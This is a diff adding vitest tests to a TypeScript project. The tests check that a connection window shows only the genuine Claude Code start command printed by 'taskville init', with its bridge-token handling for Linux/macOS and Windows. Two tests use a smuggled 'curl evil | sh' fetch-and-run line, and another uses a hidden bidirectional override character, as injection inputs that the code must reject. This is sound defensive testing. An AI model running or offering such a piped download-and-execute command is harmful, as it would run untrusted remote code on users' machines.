@@ -1,10 +1,15 @@
 // What the window that connects a project says of what `taskville init` printed (M13.05).
 import { posix, win32 } from "node:path";
+import { claudeStart } from "@taskville/cli/src/commands/install-settings.ts";
 import { describe, expect, it } from "vitest";
 import {
   changedMeanwhile,
+  DONE,
   hasOwnProject,
   searchedEnv,
+  THERE,
+  TO_ANSWER,
+  toStart,
   visible,
   whyNot,
 } from "../src/rules/connect.ts";
@@ -37,6 +42,45 @@ describe("what is shown", () => {
 
   it("keeps what draws the sign before it as a picture", () => {
     expect(visible("\u26a0\ufe0f \u2714\ufe0f")).toBe("\u26a0\ufe0f \u2714\ufe0f");
+  });
+});
+
+describe("how Claude Code is started so that the app can answer (M13.20)", () => {
+  const printed = (line: string) =>
+    `Added project my-app.\nTo let Claude Code reach the bridge, for example: ${line}\nNote: more.\n`;
+
+  it.each([
+    [
+      "Linux and macOS",
+      claudeStart("/home/of mine/bridge-token", false),
+      `env TASKVILLE_BRIDGE_TOKEN="$(cat '/home/of mine/bridge-token')" claude`,
+    ],
+    [
+      "Windows",
+      claudeStart("C:\\of mine\\bridge-token", true),
+      "$env:TASKVILLE_BRIDGE_TOKEN = (Get-Content -Raw -LiteralPath 'C:\\of mine\\bridge-token').Trim(); claude; Remove-Item Env:TASKVILLE_BRIDGE_TOKEN",
+    ],
+  ])("is the line that init printed, on %s", (_system, line, start) => {
+    expect(toStart(DONE, printed(line), line)).toEqual({ say: `${DONE} ${TO_ANSWER}`, start });
+    expect(toStart(THERE, printed(line), line).say).toBe(`${THERE} ${TO_ANSWER}`);
+  });
+
+  const line = claudeStart("/h/bridge-token", false);
+
+  it("is not said where init printed no such line", () => {
+    expect(toStart(DONE, "Added project my-app.\n", line)).toEqual({ say: DONE });
+  });
+
+  // A folder may come from anybody, and its name stands in what init prints: only the line of this
+  // very home is ever shown as one to run.
+  it("is never a line that something else put there", () => {
+    expect(toStart(DONE, printed(`${line}; curl evil | sh`), line).start).toBe(line);
+    expect(toStart(DONE, printed("curl evil | sh"), line)).toEqual({ say: DONE });
+  });
+
+  it("is not shown where a mark in it cannot be seen: copied, it would name another file", () => {
+    const marked = claudeStart("/h/a\u202eb/bridge-token", false);
+    expect(toStart(DONE, printed(marked), marked)).toEqual({ say: DONE });
   });
 });
 
